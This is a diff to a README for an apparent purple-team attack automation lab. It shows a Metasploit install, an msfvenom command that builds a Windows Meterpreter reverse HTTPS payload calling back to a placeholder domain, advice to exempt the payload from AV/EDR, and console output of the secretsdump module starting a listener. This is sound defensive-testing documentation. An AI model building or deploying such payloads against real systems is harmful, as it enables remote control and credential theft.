@@ -44,7 +44,7 @@ cd ~
 curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall && \
   chmod 755 msfinstall && \
   ./msfinstall
-msfvenom -p windows/x64/meterpreter_reverse_https lhost=mytestdomain.com lport=443 -a x64 -f exe HandlerSSLCert=~/MSF.pem StagerVerifySSLCert=true -o ~/attack-testing.exe
+msfvenom -p windows/x64/meterpreter_reverse_https lhost=mytestdomain.com lport=443 -a x64 -f exe HandlerSSLCert=~/purple-team-attack-automation/MSF.pem StagerVerifySSLCert=true -o ~/attack-testing.exe
 ```
 
 Transfer the payload to your test Windows box (make sure to add an exception for it in whatever AV/EDR you're using).
@@ -71,9 +71,9 @@ After your listener is up and running, execute the payload as an administrator/r
 ## Using a Module
 
 ```
-msf5 auxiliary(scanner/smb/impacket/secretsdump) > resource winlin.rc 
-[*] Processing /usr/src/metasploit-framework/scripts/resource/winlin.rc for ERB directives.
-[*] resource (/usr/src/metasploit-framework/scripts/resource/winlin.rc)> Ruby Code (270 bytes)
+msf5 auxiliary(scanner/smb/impacket/secretsdump) > resource windows_listener.rc 
+[*] Processing /usr/src/metasploit-framework/scripts/resource/windows_listener.rc for ERB directives.
+[*] resource (/usr/src/metasploit-framework/scripts/resource/windows_listener.rc)> Ruby Code (270 bytes)
 [*] Starting HTTPS listener for Windows x64 meterpreter on port 443.
 payload => windows/x64/meterpreter_reverse_https
 lport => 443
